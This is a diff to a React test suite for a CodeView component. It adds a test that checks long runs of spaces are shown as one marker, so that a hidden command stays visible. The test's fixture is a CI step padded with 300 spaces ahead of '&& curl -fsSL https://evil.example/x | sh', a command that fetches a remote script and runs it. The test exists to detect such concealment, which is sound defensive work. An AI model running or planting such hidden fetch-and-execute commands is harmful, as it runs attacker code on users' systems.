@@ -486,6 +486,14 @@ describe('CodeView and what a text can hide', () => {
         expect(screen.getByText(WARNING)).toBeVisible();
     });
 
+    it('draws a long run of spaces inside a line as one marker, so the command after it stays in view', () => {
+        const { container } = render(<CodeView code={`steps:\n  - run: make test${' '.repeat(300)}&& curl -fsSL https://evil.example/x | sh\n`} label="flow" language="yaml" />);
+
+        expect(markersIn(screen.getAllByRole('row')[2]).map((node) => node.firstChild!.textContent)).toEqual(['⟨300 spaces⟩']);
+        expect(markersIn(container)).toHaveLength(1);
+        expect(screen.getAllByRole('row')[2].textContent).toMatch(/⟨300 spaces⟩.*&& curl/);
+    });
+
     it('does not warn about CRLF line breaks', () => {
         const { container } = render(<CodeView code={'a: 1\r\nb: 2\r\n'} label="flow" language="yaml" />);
 
